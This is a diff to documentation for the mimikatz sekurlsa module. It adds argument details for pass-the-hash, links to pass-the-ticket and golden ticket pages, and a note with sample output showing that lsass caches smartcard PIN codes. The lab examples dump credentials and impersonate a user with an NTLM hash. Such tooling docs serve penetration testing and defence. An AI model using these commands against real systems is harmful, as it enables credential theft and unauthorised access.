@@ -17,6 +17,8 @@ Using 'sekurlsa.log' for logfile : OK
 ```
 ...before others commands :wink:
 
+The information that can be extracted depends on the version of Windows and authentication methods: [en] http://1drv.ms/1fCWkhu
+
 > Commands: [logonpasswords](#logonpasswords), [pth](#pth), [tickets](#tickets), [dpapi](#dpapi), [minidump](#minidump), [process](#process), [searchpasswords](#searchpasswords), [msv](#msv), [wdigest](#wdigest), [kerberos](#kerberos), [tspkg](#tspkg), [livessp](#livessp), [ssp](#ssp), [credman](#credman)
 
 ## logonpasswords
@@ -63,6 +65,14 @@ SID               : S-1-5-21-2044528444-627255920-3055224092-1000
 ## pth
 > Pass-The-Hash
 
+`mimikatz` can perform
+
+**Arguments:**
+* `/user` - the username you want to impersonate, keep in mind that Administrator is not the only name for this well-known account.
+* `/domain` - the domain name - without domain or in case of local user/admin, use computer or server name, `workgroup` or whatever.
+* `/ntlm` - the `NTLM` hash of the user.
+* `/run` - _optional_ - the command line to run - default is: `cmd` to have a shell.
+
 ```
 mimikatz # sekurlsa::pth /user:utilisateur /domain:chocolate /ntlm:8e3a18d453ec2450c321003772d678d5 /run:"cmd /k dir \\win81.chocolate.local\test\flag.txt"
 user    : utilisateur
@@ -75,9 +85,9 @@ Program : cmd /k dir \\win81.chocolate.local\test\flag.txt
   \_ Data copy @ 00000000004A6300 : OK !
 ```
 
-## tickets
-## dpapi
-## minidump
+**See also:**
+* Pass-The-Ticket: [kerberos::ptt](module-~-kerberos#ptt)
+* Golden Ticket: [kerberos::golden](module-~-kerberos#golden)
 
 ```
 mimikatz # sekurlsa::minidump lsass.dmp
@@ -153,6 +163,17 @@ SID               : S-1-5-21-130452501-2365100805-3685010670-1107
 
 ## wdigest
 ## kerberos
+
+When using smartcard logon on the domain, `lsass` caches PIN code of the smartcard
+```
+mimikatz # sekurlsa::kerberos
+[...]
+        kerberos :
+         * Username : Administrateur
+         * Domain   : CHOCOLATE.LOCAL
+         * Password : (null)
+         * PIN code : 1234
+````
 ## tspkg
 ## livessp
 ## ssp
